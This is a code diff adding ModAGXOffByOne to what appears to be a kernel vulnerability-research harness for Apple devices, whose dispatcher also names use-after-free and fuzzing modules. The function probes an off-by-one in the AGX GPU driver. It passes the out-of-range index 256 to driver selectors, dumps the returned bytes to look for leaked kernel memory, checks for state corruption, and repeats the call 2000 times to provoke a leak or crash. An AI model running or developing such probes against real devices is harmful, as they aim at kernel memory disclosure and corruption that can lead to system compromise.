@@ -4309,6 +4309,98 @@ NSString *ModAGXBoundary(void) {
     return out;
 }
 
+// ---- exploit the off-by-one at index 256 on AGX G13P type=1 selectors 4/5/6 -
+// The boundary hunt found the limit is exactly 256 and 256 ITSELF is accepted:
+//   sel=4 -> 255:0xe  256:0xe  257:0xe00002c2
+//   sel=5, sel=6 identical
+// so the driver's check is arg1 <= 256 while a 256-entry table would have valid
+// indices 0..255 - index 256 is one past the end.
+//
+// The struct form of sel=4 also writes output whose non-zero byte count depends
+// on the argument (nz=1 for arg1=0, nz=2 for arg1>=1), so the call both accepts
+// the out-of-range index and returns data.
+//
+// This compares index 255 and 256 in detail - return code, output bytes, and
+// timing - and then sweeps the struct form across the whole accepted range
+// dumping the output, looking for the point where the returned bytes stop
+// matching the in-range behaviour.
+NSString *ModAGXOffByOne(void) {
+    NSMutableString *out = [NSMutableString string];
+    IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                    "IOConnectTrap2");
+    if (!t2) { [out appendString:@"IOConnectTrap2 not resolvable\n"]; return out; }
+    uint32_t type = 0;
+    io_connect_t c = gpu_open_agx(&type);
+    if (!c) { [out appendString:@"AGX user client not openable\n"]; return out; }
+    [out appendFormat:@"AGXAccelerator conn=0x%x type=%u\n", c, type];
+
+    // 1. scalar form: 255 vs 256 vs 257 on selectors 4, 5, 6, and 8 as control
+    [out appendString:@"scalar form, around the boundary:\n"];
+    const uint64_t idx[] = {0, 1, 254, 255, 256, 257, 258};
+    for (uint32_t sel = 3; sel <= 8; sel++) {
+        NSMutableString *line = [NSMutableString string];
+        for (int i = 0; i < 7; i++) {
+            uint64_t t0 = clock_gettime_nsec_np(CLOCK_MONOTONIC);
+            kern_return_t kr = t2(c, sel, 2, idx[i]);
+            uint64_t dt = (clock_gettime_nsec_np(CLOCK_MONOTONIC) - t0) / 1000ULL;
+            [line appendFormat:@" %llu:%#x/%lluus", (unsigned long long)idx[i],
+                kr, (unsigned long long)dt];
+        }
+        [out appendFormat:@"  sel=%u ->%@\n", sel, line];
+    }
+
+    // 2. struct form: dump the output for a spread of indices
+    [out appendString:@"struct form, output dump:\n"];
+    const size_t N = 512;
+    uint8_t *buf = (uint8_t *)calloc(1, N);
+    if (buf) {
+        const uint64_t sweep[] = {0, 1, 2, 8, 64, 128, 200, 254, 255, 256, 257};
+        for (uint32_t sel = 4; sel <= 6; sel++) {
+            for (int i = 0; i < 11; i++) {
+                memset(buf, 0, N);
+                *(uint64_t *)(buf + 0) = 2;
+                *(uint64_t *)(buf + 8) = sweep[i];
+                size_t outn = N;
+                kern_return_t kr = IOConnectCallStructMethod(c, sel, buf, N,
+                                                            buf, &outn);
+                int nz = 0; size_t firstNz = 0;
+                for (size_t j = 0; j < outn; j++)
+                    if (buf[j]) { if (!nz) firstNz = j; nz++; }
+                NSMutableString *hx = [NSMutableString string];
+                for (size_t j = 0; j < outn && j < 32; j++)
+                    [hx appendFormat:@"%02x", buf[j]];
+                [out appendFormat:@"  sel=%u idx=%llu kr=%#x out=%zu nz=%d "
+                             @"first=%zu [%@]\n",
+                    sel, (unsigned long long)sweep[i], kr, outn, nz, firstNz, hx];
+            }
+        }
+        free(buf);
+    }
+
+    // 3. does the out-of-range index change any later call's behaviour?
+    [out appendString:@"state check after touching index 256:\n"];
+    for (uint32_t sel = 0; sel < 17; sel++) {
+        kern_return_t before = t2(c, sel, 2, 2);
+        t2(c, 4, 2, 256);                      // the out-of-range index
+        kern_return_t after = t2(c, sel, 2, 2);
+        if (before != after)
+            [out appendFormat:@"  sel=%u changed: %#x -> %#x\n", sel, before, after];
+    }
+
+    // 4. repeated out-of-range calls, looking for a leak or a crash
+    [out appendString:@"256 hammered 2000 times:\n"];
+    int ok = 0, other = 0;
+    for (int i = 0; i < 2000; i++) {
+        kern_return_t kr = t2(c, 4, 2, 256);
+        if (kr == (kern_return_t)0xe) ok++;
+        else other++;
+    }
+    [out appendFormat:@"  kr=0xe %d times, other %d times\n", ok, other];
+    IOServiceClose(c);
+    [out appendString:@"off-by-one probe done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -4376,6 +4468,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"selector fuzz"])      return ModSelectorFuzz();
     if ([name hasPrefix:@"agx sel4"])           return ModAGXSel4();
     if ([name hasPrefix:@"agx boundary"])       return ModAGXBoundary();
+    if ([name hasPrefix:@"agx offbyone"])       return ModAGXOffByOne();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
